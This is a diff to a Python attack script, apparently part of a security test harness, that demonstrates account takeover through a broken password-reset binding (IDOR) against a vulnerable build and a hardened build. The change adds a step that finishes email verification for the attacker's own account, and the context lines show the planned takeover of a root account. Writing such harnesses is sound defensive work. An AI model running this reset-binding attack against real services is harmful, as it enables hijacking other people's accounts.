@@ -41,6 +41,16 @@ VICTIM_ADMIN = "root@corp.example"       # the account the attacker does NOT own
 ATTACKER_CHOSEN_PW = "i_now_own_root_1"
 
 
+def complete_verification(email):
+    """If the target uses email verification (hardened build), finish it the
+    way a real user would: read our OWN inbox and follow the link. The
+    vulnerable build has no verification step, so this does nothing there.
+    Needs HARNESS_EXPOSE_TOKENS=1 on the hardened build to see the token."""
+    mail = (requests.get(f"{BASE}/outbox").json() or {}).get(email) or {}
+    if mail.get("kind") == "verify" and mail.get("token"):
+        requests.post(f"{BASE}/verify-email", json={"token": mail["token"]})
+
+
 def main():
     print("=" * 68)
     print("ATTACK #8 - IDOR / broken account binding on password reset")
@@ -55,6 +65,7 @@ def main():
     # Step 1: attacker registers a normal account they fully control.
     requests.post(f"{BASE}/register", json={
         "username": "attacker", "email": ATTACKER_EMAIL, "password": ATTACKER_PW})
+    complete_verification(ATTACKER_EMAIL)   # hardened build: verify own address
     print(f"[*] Attacker registered own account: {ATTACKER_EMAIL}")
 
     # Step 2: attacker requests a reset for THEIR OWN account -> a token they
